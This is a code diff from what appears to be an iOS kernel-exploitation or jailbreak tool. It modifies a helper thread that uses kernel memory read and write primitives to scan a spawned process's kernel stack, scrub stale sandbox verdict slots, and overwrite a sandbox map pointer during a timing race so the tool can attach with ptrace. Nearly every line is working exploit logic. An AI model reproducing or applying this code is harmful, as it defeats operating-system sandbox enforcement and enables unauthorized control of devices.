@@ -1784,7 +1784,9 @@ typedef struct {
     uint64_t sbLo;
     uint64_t sbHi;
     uint64_t kstackBase;
+    uint64_t baseKsp;
     volatile int ready;
+    volatile int go;
     volatile int finished;
     volatile int verdictHit;
     volatile int mapPatched;
@@ -1890,7 +1892,7 @@ static int EPSpawnScanStack(TCKernel *kernel, EPSpawnPatchCtx *ctx,
         /* 2) Track the highest active return address into kern_exec; its slot
          * is kern_exec_sp-8, and kern_exec's saved x25 slot for the current
          * callee is slot-0x40. */
-        if (v >= ctx->kernLo && v < ctx->kernHi) {
+        if (ctx->verdictHit && v >= ctx->kernLo && v < ctx->kernHi) {
             if (slot > bestKernSlot) {
                 bestKernSlot = slot;
                 bestKernLr = v;
@@ -1906,43 +1908,128 @@ static int EPSpawnScanStack(TCKernel *kernel, EPSpawnPatchCtx *ctx,
     return actions;
 }
 
+static int EPSpawnScrubStale(TCKernel *kernel, EPSpawnPatchCtx *ctx) {
+    uint64_t ksRaw = 0;
+    if (!EPRead(kernel, ctx->targetThread + 0x150, &ksRaw, 8)) return 0;
+    uint64_t kstack = EPNormalizePointer(ksRaw);
+    if (!EPIsKernelPointer(kstack)) return 0;
+    uint64_t base = kstack & ~0x3fffULL;
+    uint8_t *buf = malloc(0x4000);
+    if (!buf) return 0;
+    for (size_t off = 0; off < 0x4000; off += 0x1000) {
+        if (!EPRead(kernel, base + off, buf + off, 0x1000)) {
+            free(buf);
+            return 0;
+        }
+    }
+    int scrubbed = 0;
+    const uint64_t *words = (const uint64_t *)buf;
+    for (size_t i = 0; i + 5 < 0x4000 / 8; ++i) {
+        uint64_t v = EPNormalizePointer(words[i]);
+        if (v < ctx->sbLo || v >= ctx->sbHi) continue;
+        uint64_t slot = base + (uint64_t)i * 8;
+        uint64_t res = 0;
+        if (!EPRead(kernel, slot + 0x20, &res, 8)) continue;
+        if ((res >> 32) != 0x60000005ULL) continue;
+        uint64_t zero = 0;
+        if ([kernel writeBuffer:slot + 0x20 input:&zero size:8])
+            scrubbed++;
+    }
+    free(buf);
+    return scrubbed;
+}
+
+static uint64_t EPSpawnReadKSP(TCKernel *kernel, EPSpawnPatchCtx *ctx) {
+    uint64_t ksRaw = 0;
+    if (!EPRead(kernel, ctx->targetThread + 0x150, &ksRaw, 8)) return 0;
+    uint64_t kstack = EPNormalizePointer(ksRaw);
+    if (!EPIsKernelPointer(kstack)) return 0;
+    uint64_t kspRaw = 0;
+    if (!EPRead(kernel, kstack + 0x60, &kspRaw, 8)) return 0;
+    uint64_t ksp = EPNormalizePointer(kspRaw);
+    return EPIsKernelPointer(ksp) ? ksp : 0;
+}
+
 static void *EPSpawnPatchHelper(void *arg) {
     EPSpawnPatchCtx *ctx = (EPSpawnPatchCtx *)arg;
     TCKernel *kernel = TCKernel.shared;
     uint8_t *buf = malloc(0x4000);
+    ctx->baseKsp = EPSpawnReadKSP(kernel, ctx);
     ctx->ready = 1;
+    while (!ctx->go && !ctx->finished) usleep(100);
     uint64_t t0 = EPSpawnNowMs();
     unsigned iters = 0;
-    BOOL unlockedOnce = NO;
+    uint64_t lastKsp = 0;
+    int stableCount = 0;
+    uint64_t lastVerdictMs = 0;
+    int seenVerdict = 0;
+    BOOL needRearm = NO;
     while (!ctx->finished && buf) {
         uint64_t elapsed = EPSpawnNowMs() - t0;
         if (elapsed > 6000) break;
         ++iters;
-        if (!ctx->lrFound || (iters & 0x3f) == 0) {
-            (void)EPSpawnScanStack(kernel, ctx, buf);
+        if (needRearm && EPSpawnNowMs() - lastVerdictMs >= 1) {
+            uint64_t dummy = 0;
+            uint32_t lw = [kernel read32OrZero:ctx->lockAddr + 8];
+            uint32_t nw = lw | 0x00410000u;
+            uint64_t z = 0;
+            (void)[kernel writeBuffer:ctx->msgAddr input:&z size:8];
+            (void)[kernel writeBuffer:ctx->lockAddr + 8 input:&nw size:4];
+            (void)dummy;
+            needRearm = NO;
         }
-        if (ctx->lrFound && ctx->patchLo && ctx->patchHi) {
-            uint64_t vRaw = 0;
-            if (EPRead(kernel, ctx->lrSlot, &vRaw, 8)) {
-                uint64_t v = EPNormalizePointer(vRaw);
-                ctx->lrLast = v;
-                if (v >= ctx->patchLo && v < ctx->patchHi) {
-                    if ([kernel writeBuffer:ctx->mapSlot
-                                      input:&ctx->sbMap size:8]) {
-                        ctx->mapPatched++;
+        if (ctx->verdictHit != seenVerdict) {
+            seenVerdict = ctx->verdictHit;
+            lastVerdictMs = EPSpawnNowMs();
+            needRearm = YES;
+            ctx->lrFound = 0;
+            ctx->lrSlot = 0;
+            ctx->mapSlot = 0;
+        }
+        uint64_t ksp = EPSpawnReadKSP(kernel, ctx);
+        if (!ctx->verdictHit) {
+            if (ksp && ksp != ctx->baseKsp) {
+                if (ksp == lastKsp) {
+                    stableCount++;
+                } else {
+                    lastKsp = ksp;
+                    stableCount = 1;
+                }
+                if (stableCount >= 3) {
+                    int acts = EPSpawnScanStack(kernel, ctx, buf);
+                    if (acts > 0) {
+                        ctx->lrFound = 0;
+                        ctx->lrSlot = 0;
+                        ctx->mapSlot = 0;
                     }
                 }
+            } else {
+                stableCount = 0;
             }
+            if (!ctx->verdictHit && elapsed > 1500) {
+                EPSpawnClearLock(kernel, ctx);
+            }
+            usleep(150);
+            continue;
         }
-        if (!ctx->lrFound && !unlockedOnce && elapsed > 1800) {
-            EPSpawnClearLock(kernel, ctx);
-            unlockedOnce = YES;
+        if (!ctx->lrFound || (iters & 0x1f) == 0) {
+            (void)EPSpawnScanStack(kernel, ctx, buf);
         }
-        if (ctx->lrFound) {
-            /* tight-ish poll: one 8-byte KWR read per iteration */
-            if ((iters & 7) == 0) usleep(50);
-        } else {
-            usleep(200);
+        if (!ctx->lrFound) {
+            usleep(80);
+            continue;
+        }
+        uint64_t vRaw = 0;
+        if (EPRead(kernel, ctx->lrSlot, &vRaw, 8)) {
+            uint64_t v = EPNormalizePointer(vRaw);
+            ctx->lrLast = v;
+            if (ctx->patchLo && ctx->patchHi &&
+                v >= ctx->patchLo && v < ctx->patchHi) {
+                if ([kernel writeBuffer:ctx->mapSlot
+                                  input:&ctx->sbMap size:8]) {
+                    ctx->mapPatched++;
+                }
+            }
         }
     }
     EPSpawnClearLock(kernel, ctx);
@@ -2051,6 +2138,9 @@ BOOL TCExecSpawnChildAttachProbe(NSString **summary, NSError **error) {
     uint64_t lw0 = 0, m0 = 0;
     BOOL armed = EPSpawnArmLock(kernel, lockAddr, &lw0, &m0);
     ctx.msgAddr = msgAddr;
+    int scrubbed = EPSpawnScrubStale(kernel, &ctx);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPSPAWN scrub staleSandboxSlots=%d", scrubbed]);
     pthread_t helper;
     int pr = pthread_create(&helper, NULL, EPSpawnPatchHelper, &ctx);
     if (pr != 0) {
@@ -2059,6 +2149,7 @@ BOOL TCExecSpawnChildAttachProbe(NSString **summary, NSError **error) {
         return NO;
     }
     while (!ctx.ready) usleep(500);
+    ctx.go = 1;
     posix_spawnattr_t attr;
     posix_spawnattr_init(&attr);
     posix_spawnattr_setflags(&attr, 0x0080 /* POSIX_SPAWN_START_SUSPENDED */);
@@ -2133,6 +2224,7 @@ BOOL TCExecSpawnChildAttachProbe(NSString **summary, NSError **error) {
             int ar = -999;
             if (pr2 == 0) {
                 while (!actx.ready) usleep(500);
+                actx.go = 1;
                 ar = ptrace(14 /* PT_ATTACHEXC */, child, NULL, 0);
                 int ae = errno;
                 actx.finished = 1;
